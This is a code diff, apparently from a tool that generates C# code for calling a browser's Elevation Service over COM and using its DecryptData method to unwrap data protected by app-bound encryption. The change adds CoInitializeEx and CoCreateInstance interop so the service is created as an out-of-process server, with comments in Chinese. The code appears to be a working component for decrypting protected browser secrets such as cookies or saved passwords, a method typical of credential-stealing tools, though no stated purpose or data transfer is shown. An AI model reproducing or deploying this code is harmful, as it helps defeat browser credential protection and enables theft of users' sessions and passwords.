@@ -881,6 +881,9 @@ ${g.edgeLayout ? '  int P1(); int P2(); int P3();\n' : ''}  int RunRecoveryCRXEl
   int DecryptData(IntPtr ciphertext, out IntPtr plaintext, out uint lastError);
 }
 public static class LangchiElevator {
+  [DllImport("ole32.dll")] static extern int CoInitializeEx(IntPtr reserved, uint coInit);
+  [DllImport("ole32.dll")] static extern int CoCreateInstance(ref Guid clsid,
+    IntPtr outer, uint clsContext, ref Guid iid, out IntPtr instance);
   [DllImport("ole32.dll")] static extern int CoSetProxyBlanket(IntPtr proxy,
     uint authnSvc, uint authzSvc, IntPtr serverPrincName, uint authnLevel,
     uint impLevel, IntPtr authInfo, uint capabilities);
@@ -909,9 +912,18 @@ public static class LangchiElevator {
     return Convert.ToBase64String(plain);
   }
   public static string Decrypt(string clsid, byte[] cipher) {
-    Type t = Type.GetTypeFromCLSID(new Guid(clsid));
-    if (t == null) throw new Exception("Elevation Service COM 类未注册（浏览器没装或版本太旧）");
-    object obj = Activator.CreateInstance(t);
+    // Elevation Service 是进程外 COM 服务器，显式 CLSCTX_LOCAL_SERVER 创建
+    CoInitializeEx(IntPtr.Zero, 0x2);
+    Guid clsidGuid = new Guid(clsid);
+    Guid iidUnknown = new Guid("00000000-0000-0000-C000-000000000046");
+    IntPtr unkPtr;
+    int hrCreate = CoCreateInstance(ref clsidGuid, IntPtr.Zero, 0x4,
+      ref iidUnknown, out unkPtr);
+    if (hrCreate != 0 || unkPtr == IntPtr.Zero)
+      throw new Exception("CoCreateInstance Elevation Service HRESULT 0x" +
+        hrCreate.ToString("X8") + "（浏览器没装或版本太旧）");
+    object obj = Marshal.GetObjectForIUnknown(unkPtr);
+    Marshal.Release(unkPtr);
     string errNew = null;
     try { return TryOne(obj, cipher, true); }
     catch (Exception e) { errNew = e.Message; }
